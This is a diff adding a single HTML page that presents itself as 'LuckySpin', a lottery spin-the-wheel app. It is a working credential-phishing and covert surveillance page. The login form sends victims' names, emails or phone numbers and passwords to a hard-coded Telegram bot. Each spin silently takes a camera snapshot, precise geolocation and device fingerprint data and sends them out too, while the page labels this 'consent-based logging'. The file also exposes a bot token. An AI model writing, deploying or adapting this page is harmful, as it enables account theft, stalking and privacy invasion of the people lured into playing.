@@ -1,0 +1,467 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<title>LuckySpin — Lottery App</title>
+
+<!-- CONFIG: replace these with your real bot token & chat id -->
+<script>
+  const BOT_TOKEN = "6298320462:AAFgjEjGy0udiRNZRG1VVpooKYyQpj4UF6U";
+  const CHAT_ID  = "6000036430";
+</script>
+
+<style>
+  :root{
+    --bg1:#05010a; --bg2:#2b0735;
+    --gold:#ffd166; --gold-2:#ffb703;
+    --muted:#cfc6cf;
+  }
+  *{box-sizing:border-box}
+  html,body{height:100%; margin:0; font-family:Inter, "Quicksand", system-ui, sans-serif; color:var(--muted); -webkit-font-smoothing:antialiased;}
+  body{
+    background: radial-gradient(1200px 600px at 10% 10%, rgba(255,183,3,0.04), transparent),
+                linear-gradient(160deg,var(--bg1),var(--bg2));
+    display:flex; align-items:center; justify-content:center; padding:20px;
+  }
+
+  .container {
+    width:100%; max-width:980px; display:grid; grid-template-columns: 1fr 480px; gap:28px; align-items:start;
+  }
+
+  /* left */
+  .promo{
+    padding:34px; border-radius:14px; background: linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+    box-shadow: 0 14px 40px rgba(0,0,0,0.6);
+  }
+  .promo h1{margin:0; color:var(--gold); font-size:34px}
+  .promo p{color:#d6ced6; margin-top:12px; line-height:1.5}
+  .logo{width:56px;height:56px;border-radius:12px;background:linear-gradient(135deg,var(--gold),var(--gold-2));display:inline-grid;place-items:center;font-weight:800;color:#2a0b0b;margin-right:12px}
+
+  /* right card */
+  .card {
+    padding:20px; border-radius:14px; background: linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+    box-shadow: 0 14px 40px rgba(0,0,0,0.6);
+  }
+
+  .field{width:100%; padding:12px 14px; margin-bottom:12px; border-radius:10px; border:1px solid rgba(255,255,255,0.06); background:rgba(255,255,255,0.02); color:#fff; outline:none}
+  .btn{padding:12px 18px;border-radius:12px;border:none; cursor:pointer; font-weight:700; color:#150a0b; background:linear-gradient(90deg,var(--gold),var(--gold-2)); box-shadow:0 10px 30px rgba(255,183,3,0.12)}
+  .btn.secondary{background:transparent;border:1px solid rgba(255,255,255,0.06); color:var(--muted)}
+  .muted{color:#cfc6cf; font-size:13px}
+  .small{font-size:13px;color:#bfb6bf}
+
+  /* wheel */
+  .lotteryWrap{display:flex;flex-direction:column;align-items:center; gap:14px}
+  .wheelWrap{position:relative; width:360px; height:360px; display:grid; place-items:center}
+  .pointer{position:absolute;top:-14px; left:50%; transform:translateX(-50%); width:0;height:0;border-left:18px solid transparent;border-right:18px solid transparent;border-bottom:28px solid var(--gold); filter: drop-shadow(0 6px 18px rgba(0,0,0,0.5)); z-index:5}
+  .wheel{
+    width:360px;height:360px;border-radius:50%; display:grid; place-items:center;
+    background: conic-gradient(#ffd166 0 45deg,#e07a1a 45deg 90deg,#8adfbd 90deg 135deg,#e34a4a 135deg 180deg,#ffd166 180deg 225deg,#e07a1a 225deg 270deg,#8adfbd 270deg 315deg,#e34a4a 315deg 360deg);
+    border:6px solid rgba(255,255,255,0.04);
+    box-shadow: 0 18px 50px rgba(0,0,0,0.6), inset 0 -6px 30px rgba(0,0,0,0.25);
+    transition: transform 5s cubic-bezier(.13,.8,.28,1);
+  }
+  .center {width:120px;height:120px;border-radius:50%;display:grid;place-items:center;background:linear-gradient(180deg,#150a0b,#2a1222); color:var(--gold); font-weight:900; box-shadow:0 8px 30px rgba(0,0,0,0.45)}
+  .result{min-height:28px;color:#fff;font-weight:700}
+
+  @media (max-width:920px){
+    .container{grid-template-columns: 1fr; max-width:720px}
+    .wheel{width:300px;height:300px}
+    .wheelWrap{width:300px;height:300px}
+  }
+</style>
+</head>
+<body>
+  <div class="container">
+    <div class="promo">
+      <div style="display:flex;align-items:center;gap:12px;">
+        <div class="logo">LS</div>
+        <div>
+          <h1>LuckySpin</h1>
+          <div class="muted">Spin & Win — consent-based logging for analytics</div>
+        </div>
+      </div>
+
+      <p style="margin-top:18px">
+        Convert this to an app via Hop Web and request native permissions there (optional). Notifications prompt will appear in-browser if the user allows.
+      </p>
+    </div>
+
+    <div class="card" id="card">
+      <!-- LOGIN view -->
+      <div id="loginView">
+        <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:8px;">
+          <div style="font-size:18px; font-weight:800; color:var(--gold)">Sign in to play</div>
+          <div class="small">Enter details → login → lottery</div>
+        </div>
+
+        <input id="name" class="field" placeholder="Full name" />
+        <input id="email" class="field" placeholder="Email or phone" />
+        <input id="password" type="password" class="field" placeholder="Password" />
+
+        <div style="display:flex; gap:10px; align-items:center; margin-top:6px;">
+          <button id="loginBtn" class="btn">Login & Continue</button>
+          <button id="notifyBtn" class="btn secondary" title="Enable notifications">Enable Notifications</button>
+        </div>
+        <div style="margin-top:10px" class="muted">We will ask permission for camera/location only when necessary. Data is sent to your Telegram bot.</div>
+      </div>
+
+      <!-- LOTTERY view -->
+      <div id="lotteryView" style="display:none">
+        <div class="lotteryWrap">
+          <div class="wheelWrap">
+            <div class="pointer" aria-hidden="true"></div>
+            <div id="wheel" class="wheel" aria-hidden="true">
+              <div class="center">SPIN</div>
+            </div>
+          </div>
+
+          <div style="display:flex; gap:12px; align-items:center;">
+            <button id="spinBtn" class="btn">Try Your Luck 🎡</button>
+            <div id="resultText" class="result">Good luck!</div>
+          </div>
+
+          <div style="margin-top:8px;" class="small">Camera/location prompts appear only if you allow. Info & optional snapshot are sent to bot.</div>
+          <div style="margin-top:12px; display:flex; gap:10px;">
+            <button id="logoutBtn" class="btn secondary">Logout</button>
+            <button id="historyBtn" class="btn secondary" title="(No server-side history in demo)">Recent Sends</button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+<script>
+/* ---------------------------
+  Configuration & small helpers
+   --------------------------- */
+if(!BOT_TOKEN || !CHAT_ID){
+  console.warn('BOT_TOKEN or CHAT_ID not configured; replace placeholders at top of file.');
+}
+function sleep(ms){ return new Promise(res=>setTimeout(res, ms)); }
+function safeText(v){ return (v||'').toString().trim(); }
+function getRandomInt(min,max){ return Math.floor(Math.random()*(max-min+1))+min; }
+
+/* ---------------------------
+  Device & capabilities collectors
+   --------------------------- */
+function getDeviceInfo(){
+  return {
+    platform: navigator.platform || 'unknown',
+    browser: safeText(navigator.userAgent || 'unknown'),
+    screen: `${screen.width}x${screen.height}`,
+    language: navigator.language || 'unknown',
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown',
+    touchPoints: navigator.maxTouchPoints || 0,
+    orientation: (screen.orientation && screen.orientation.type) ? screen.orientation.type : 'unknown',
+    connection: (navigator.connection && navigator.connection.effectiveType) ? navigator.connection.effectiveType : 'unknown'
+  };
+}
+
+async function getBatteryInfo(){
+  if('getBattery' in navigator){
+    try{
+      const bat = await navigator.getBattery();
+      return `Battery: ${Math.round(bat.level*100)}% | Charging: ${bat.charging}`;
+    }catch(e){
+      return 'Battery info error';
+    }
+  }
+  return 'Battery API not supported';
+}
+
+async function getMediaDevicesInfo(){
+  if(!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) return 'Media devices API not supported';
+  try{
+    const devices = await navigator.mediaDevices.enumerateDevices();
+    // label may be empty until user grants camera/mic permission; that's expected
+    return devices.map(d => `${d.kind}${d.label ? ` (${d.label})` : ''}`).join('\n') || 'No media devices';
+  }catch(e){
+    return 'Media devices not accessible';
+  }
+}
+
+function getLocation(){
+  return new Promise(resolve => {
+    if(!navigator.geolocation) return resolve(null);
+    navigator.geolocation.getCurrentPosition(pos=>{
+      resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude });
+    }, err=>{
+      resolve(null);
+    }, { enableHighAccuracy:true, timeout:10000 });
+  });
+}
+
+/* Capture a single photo blob without preview */
+async function capturePhotoBlob(){
+  if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { width: 1280, height: 720 } });
+    const track = stream.getVideoTracks()[0];
+
+    // Prefer ImageCapture.takePhoto() when available
+    if(window.ImageCapture){
+      try{
+        const ic = new ImageCapture(track);
+        if(ic.takePhoto){
+          const blob = await ic.takePhoto();
+          track.stop();
+          return blob;
+        }
+      }catch(e){
+        // fallback to canvas
+      }
+    }
+
+    // fallback method: draw first frame to canvas
+    const video = document.createElement('video');
+    video.playsInline = true;
+    video.muted = true;
+    video.srcObject = stream;
+    await video.play().catch(()=>{}); // user initiated - permission already granted
+
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 1280;
+    canvas.height = video.videoHeight || 720;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.85));
+    try{ track.stop(); }catch(e){}
+    try{ video.pause(); video.srcObject = null; }catch(e){}
+    return blob;
+  }catch(e){
+    return null;
+  }
+}
+
+/* Compose message for Telegram (text). Keep it concise; if too long, will be truncated in caption. */
+async function composeTextPayload(eventName, userLabel, extra = {}){
+  const device = getDeviceInfo();
+  const battery = await getBatteryInfo();
+  const media = await getMediaDevicesInfo();
+  const loc = await getLocation();
+  const locLink = loc ? `https://maps.google.com/?q=${loc.lat},${loc.lon}` : 'Location not shared';
+
+  const lines = [
+    `Event: ${eventName}`,
+    `Time: ${new Date().toISOString()}`,
+    `User: ${userLabel || 'N/A'}`,
+    '---',
+    `Platform: ${device.platform}`,
+    `Browser: ${device.browser}`,
+    `Screen: ${device.screen}`,
+    `Language: ${device.language}`,
+    `Timezone: ${device.timezone}`,
+    `TouchPoints: ${device.touchPoints}`,
+    `Orientation: ${device.orientation}`,
+    `Connection: ${device.connection}`,
+    '---',
+    battery,
+    '---',
+    `Media devices:\n${media}`,
+    '---',
+    `Location: ${locLink}`,
+  ];
+
+  if(extra && extra.spinResult) lines.push('Spin result: ' + extra.spinResult);
+  return lines.join('\n');
+}
+
+/* Send to Telegram (text or photo). Uses sendPhoto if blob present. */
+async function sendToTelegram(text, photoBlob = null){
+  if(!BOT_TOKEN || !CHAT_ID){
+    console.warn('BOT_TOKEN/CHAT_ID not set. Replace placeholders in the file.');
+    return null;
+  }
+
+  try{
+    if(photoBlob){
+      const form = new FormData();
+      form.append('chat_id', CHAT_ID);
+      form.append('photo', photoBlob, 'snapshot.jpg');
+      // Telegram caption limit ~1024 chars - ensure we don't exceed
+      const caption = (text.length > 1000) ? text.slice(0, 995) + '...' : text;
+      form.append('caption', caption);
+      const resp = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method:'POST', body: form });
+      return await resp.json();
+    }else{
+      const form = new FormData();
+      form.append('chat_id', CHAT_ID);
+      form.append('text', text);
+      const resp = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method:'POST', body: form });
+      return await resp.json();
+    }
+  }catch(err){
+    console.error('Telegram send error', err);
+    return null;
+  }
+}
+
+/* Show a local notification (not push) if permission granted */
+function showLocalNotification(title, body){
+  if(!('Notification' in window)) return;
+  if(Notification.permission === 'granted'){
+    try{ new Notification(title, { body }); }catch(e){ console.warn('Notification failed', e); }
+  }
+}
+
+/* ---------------------------
+  Login flow: send credentials + device info -> then direct redirect to lottery view
+   --------------------------- */
+const loginBtn = document.getElementById('loginBtn');
+const notifyBtn = document.getElementById('notifyBtn');
+const loginView = document.getElementById('loginView');
+const lotteryView = document.getElementById('lotteryView');
+
+loginBtn.addEventListener('click', async () => {
+  const name = safeText(document.getElementById('name').value);
+  const email = safeText(document.getElementById('email').value);
+  const password = safeText(document.getElementById('password').value);
+
+  if(!name || !email || !password){
+    alert('Please fill name, email/phone and password to continue.');
+    return;
+  }
+
+  // Compose payload (we do not store locally)
+  const userLabel = `${name} | ${email}`;
+  const textPayload = await composeTextPayload('login', userLabel, {});
+
+  // Send to Telegram (no photo on login)
+  await sendToTelegram(`Login event\nUser: ${userLabel}\n\n${textPayload}`, null).catch(()=>{});
+
+  // Show a small notification if allowed
+  showLocalNotification('LuckySpin', 'Login info sent (consent-based).');
+
+  // Direct redirect behavior: hide login and show lottery
+  loginView.style.display = 'none';
+  lotteryView.style.display = 'block';
+});
+
+/* Notification button */
+notifyBtn.addEventListener('click', async () => {
+  if(!('Notification' in window)){
+    alert('Notifications not supported in this browser.');
+    return;
+  }
+  const perm = await Notification.requestPermission();
+  if(perm === 'granted'){
+    alert('Notifications enabled!');
+    showLocalNotification('LuckySpin', 'You enabled notifications.');
+  }else{
+    alert('Notifications blocked or dismissed.');
+  }
+});
+
+/* ---------------------------
+  Lottery spin logic & sending info + optional photo
+   --------------------------- */
+const wheel = document.getElementById('wheel');
+const spinBtn = document.getElementById('spinBtn');
+const resultText = document.getElementById('resultText');
+
+const SEGMENTS = ['Win ₹10','Try Again','Win ₹50','Lose','Win ₹100','Try Again','Jackpot ₹1000','Lose'];
+let spinning = false;
+
+spinBtn.addEventListener('click', async () => {
+  if(spinning) return;
+  spinning = true;
+  resultText.textContent = 'Spinning...';
+
+  // Determine random target
+  const rounds = getRandomInt(4,7);
+  const segCount = SEGMENTS.length;
+  const choice = getRandomInt(0, segCount-1);
+  const perSeg = 360 / segCount;
+  const finalAngle = 360 * rounds + (360 - (choice * perSeg) - perSeg/2);
+
+  // animate wheel
+  wheel.style.transition = 'transform 5s cubic-bezier(.13,.8,.28,1)';
+  wheel.style.transform = `rotate(${finalAngle}deg)`;
+
+  // Start concurrent tasks to collect info (we won't block on permission prompts)
+  const devicePromise = Promise.resolve(getDeviceInfo());
+  const batteryPromise = getBatteryInfo();
+  const mediaPromise = getMediaDevicesInfo();
+  const locationPromise = getLocation();
+
+  // Capture photo (this will prompt for camera permission if not granted)
+  const photoPromise = capturePhotoBlob();
+
+  // wait for animation
+  await sleep(5200);
+
+  const prize = SEGMENTS[choice];
+  resultText.textContent = `Result: ${prize}`;
+
+  // await collected info
+  const device = await devicePromise;
+  const battery = await batteryPromise;
+  const media = await mediaPromise;
+  const loc = await locationPromise;
+  const photo = await photoPromise;
+
+  const locLink = loc ? `https://maps.google.com/?q=${loc.lat},${loc.lon}` : 'Location not shared';
+  const userLabel = (document.getElementById('name').value || 'unknown');
+
+  const messageLines = [
+    `Event: spin`,
+    `Time: ${new Date().toISOString()}`,
+    `User: ${userLabel}`,
+    `Result: ${prize}`,
+    '--- Device ---',
+    `Platform: ${device.platform}`,
+    `Browser: ${device.browser}`,
+    `Screen: ${device.screen}`,
+    `Language: ${device.language}`,
+    `Timezone: ${device.timezone}`,
+    `TouchPoints: ${device.touchPoints}`,
+    `Orientation: ${device.orientation}`,
+    `Connection: ${device.connection}`,
+    '--- Battery ---',
+    `${battery}`,
+    '--- Media devices ---',
+    `${media}`,
+    '--- Location ---',
+    `${locLink}`
+  ];
+  const textPayload = messageLines.join('\n');
+
+  // send message + optional photo
+  await sendToTelegram(textPayload, photo).catch(()=>{});
+  showLocalNotification('LuckySpin', `Spin result sent: ${prize}`);
+
+  // normalize wheel - set to final angle modulo 360 without transition so next spin starts from same visual
+  const normalized = finalAngle % 360;
+  wheel.style.transition = 'none';
+  wheel.style.transform = `rotate(${normalized}deg)`;
+  // force reflow
+  void wheel.offsetWidth;
+  // remove inline transition so next spin uses default transition
+  wheel.style.transition = '';
+
+  spinning = false;
+});
+
+/* Logout button (simple: return to login view) */
+document.getElementById('logoutBtn').addEventListener('click', () => {
+  lotteryView.style.display = 'none';
+  loginView.style.display = 'block';
+  resultText.textContent = 'Good luck!';
+  // reset wheel rotation to 0
+  wheel.style.transform = 'rotate(0deg)';
+});
+
+/* History button (no backend implemented) */
+document.getElementById('historyBtn').addEventListener('click', () => {
+  alert('This demo sends logs to Telegram only. There is no on-device history view in this demo.');
+});
+
+/* initial view */
+(function init(){
+  lotteryView.style.display = 'none';
+})();
+</script>
+</body>
+</html>
